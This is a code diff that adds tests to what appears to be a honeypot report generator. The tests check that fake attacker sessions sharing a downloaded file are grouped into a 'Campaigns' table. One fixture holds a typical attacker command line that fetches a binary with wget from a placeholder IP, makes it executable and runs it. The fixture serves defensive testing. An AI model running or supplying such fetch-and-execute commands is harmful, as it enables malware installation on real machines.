@@ -114,3 +114,21 @@ def test_credentials_tables_escape_attacker_text():
     assert "\x1b" not in page  # no raw escape byte reaches the page
     assert "pw" + "\\" + "x1b[2J" in page  # it's shown as the four characters \x1b
     assert "<code>root / 123456</code></td><td class=num>1</td>" in page
+
+
+def test_campaigns_and_files_tables():
+    from helpers import T0
+
+    from honeylab.sessions import Download
+
+    script = ["cd /tmp; wget http://198.51.100.20/x; chmod +x x; ./x", "rm -rf x"]
+    a, b = make_session(script), make_session(script)
+    b.id, b.src_ip = "b" * 12, "198.51.100.9"
+    a.downloads = b.downloads = [Download(T0, "http://198.51.100.20/x", "a" * 64)]
+    page = render(build_report([a, b]))
+    assert "<h2>Campaigns</h2>" in page and "<td>file + shape</td>" in page
+    assert f"<code>{'a' * 64}</code></td><td class=num>2</td><td class=num>2</td>" in page
+
+
+def test_no_campaigns_message():
+    assert "No two sessions shared" in render(build_report([make_session()]))
